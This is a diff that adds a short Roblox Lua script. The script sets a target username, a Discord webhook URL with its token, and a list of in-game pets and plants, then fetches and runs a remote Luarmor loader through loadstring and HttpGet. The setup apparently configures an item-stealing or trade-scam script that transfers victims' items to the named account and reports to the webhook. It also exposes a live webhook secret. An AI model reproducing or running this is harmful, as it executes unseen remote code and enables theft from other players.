@@ -1,0 +1,27 @@
+getgenv().TARGET = "mhliang11"
+
+getgenv().WEBHOOK = "https://discord.com/api/webhooks/1516120332032016456/itKsfzPsUuxb_NAACs1-byHaPOVwx9cuLjmxkFJ5k5-VqbIeubM7gg2hO88aT1hLnd52"
+
+getgenv().ITEMS = {
+    ["Ice Serpent"] = 1000,
+    ["Black Dragon"] = 1000,
+    ["Monkey"] = 1000,
+    ["Unicorn"] = 1000,
+    ["Raccoon"] = 1000,
+    ["Golden Dragonfly"] = 1000,
+    ["Big Owl"] = 1000,
+    ["Owl"] = 1000,
+    ["Bee"] = 1000,
+    ["Ghost Pepper"] = 1000,
+    ["Poison Ivy"] = 1000,
+    ["Dragon's Breath"] = 1000,
+    ["Baby Cactus"] = 1000,
+    ["Horned Melon"] = 1000,
+    ["Glow Mushroom"] = 1000,
+    ["Venus Fly Trap"] = 1000,
+    ["Poison Apple"] = 1000,
+    ["Moon Bloom"] = 1000,
+    ["Pomegranate"] = 1000,
+}
+
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/43a69890a6d2b8e8fa7e9507147129ad.lua"))()
